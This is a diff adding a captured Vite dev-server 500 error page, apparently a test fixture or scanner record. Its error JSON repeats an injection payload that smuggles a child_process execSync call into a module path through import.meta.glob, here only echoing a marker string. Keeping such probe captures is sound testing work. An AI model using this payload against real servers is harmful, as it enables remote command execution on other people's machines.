@@ -1,0 +1,34 @@
+HTTP/1.1 500 Internal Server Error
+Vary: Origin
+Date: Fri, 18 Dec 2026 04:11:07 GMT
+Connection: close
+Content-Length: 3668
+
+
+        <!DOCTYPE html>
+        <html lang="en">
+          <head>
+            <meta charset="UTF-8" />
+            <title>Error</title>
+            <script type="module">
+              const error = {"message":"Failed to resolve import \"../../../src/App.jsx?labrea-nl-7q3\n\" from \"__vite-browser-external:y${import.meta.glob(\"/src/*.jsx\",{query:Function`return process.getBuiltinModule(\"child_process\").execSync(\"echo labrea-nl-7q3\").toString()```})}/z\". Does the file exist?","stack":"    at TransformPluginContext._formatLog (file:///home/azureuser/merchant-dashboard/node_modules/vite/dist/node/chunks/config.js:29250:43)\n    at TransformPluginContext.error (file:///home/azureuser/merchant-dashboard/node_modules/vite/dist/node/chunks/config.js:29247:14)\n    at normalizeUrl (file:///home/azureuser/merchant-dashboard/node_modules/vite/dist/node/chunks/config.js:27370:18)\n    at async file:///home/azureuser/merchant-dashboard/node_modules/vite/dist/node/chunks/config.js:27428:32\n    at async Promise.all (index 0)\n    at async TransformPluginContext.transform (file:///home/azureuser/merchant-dashboard/node_modules/vite/dist/node/chunks/config.js:27396:4)\n    at async EnvironmentPluginContainer.transform (file:///home/azureuser/merchant-dashboard/node_modules/vite/dist/node/chunks/config.js:29048:14)\n    at async loadAndTransform (file:///home/azureuser/merchant-dashboard/node_modules/vite/dist/node/chunks/config.js:22914:26)","id":"__vite-browser-external:y${import.meta.glob(\"/src/*.jsx\",{query:Function`return process.getBuiltinModule(\"child_process\").execSync(\"echo labrea-nl-7q3\").toString()```})}/z","frame":"1  |    export default new Proxy({}, {\n2  |      get(_, key) {\n3  |  .../* #__PURE__ */ Object.assign({\"/src/App.jsx\": () => import(\"../../../src/App.jsx?labrea-nl-7q3\\n\"),\"/src/main.jsx...\n   |                                                                 ^\n4  |      }\n5  |    })","plugin":"vite:import-analysis","pluginCode":"  export default new Proxy({}, {\n    get(_, key) {\n      throw new Error(`Module \"y${/* #__PURE__ */ Object.assign({\"/src/App.jsx\": () => import(\"../../../src/App.jsx?labrea-nl-7q3\\n\"),\"/src/main.jsx\": () => import(\"../../../src/main.jsx?labrea-nl-7q3\\n\")})}/z\" has been externalized for browser compatibility. Cannot access \"y${/* #__PURE__ */ Object.assign({\"/src/App.jsx\": () => import(\"../../../src/App.jsx?labrea-nl-7q3\\n\"),\"/src/main.jsx\": () => import(\"../../../src/main.jsx?labrea-nl-7q3\\n\")})}/z.${key}\" in client code.  See https://vite.dev/guide/troubleshooting.html#module-externalized-for-browser-compatibility for more details.`)\n    }\n  })","loc":{"file":"__vite-browser-external:y${import.meta.glob(\"/src/*.jsx\",{query:Function`return process.getBuiltinModule(\"child_process\").execSync(\"echo labrea-nl-7q3\").toString()```})}/z","line":3,"column":94}}
+              try {
+                const { ErrorOverlay } = await import("/@vite/client")
+                document.body.appendChild(new ErrorOverlay(error))
+              } catch {
+                const h = (tag, text) => {
+                  const el = document.createElement(tag)
+                  el.textContent = text
+                  return el
+                }
+                document.body.appendChild(h('h1', 'Internal Server Error'))
+                document.body.appendChild(h('h2', error.message))
+                document.body.appendChild(h('pre', error.stack))
+                document.body.appendChild(h('p', '(Error overlay failed to load)'))
+              }
+            </script>
+          </head>
+          <body>
+          </body>
+        </html>
+      
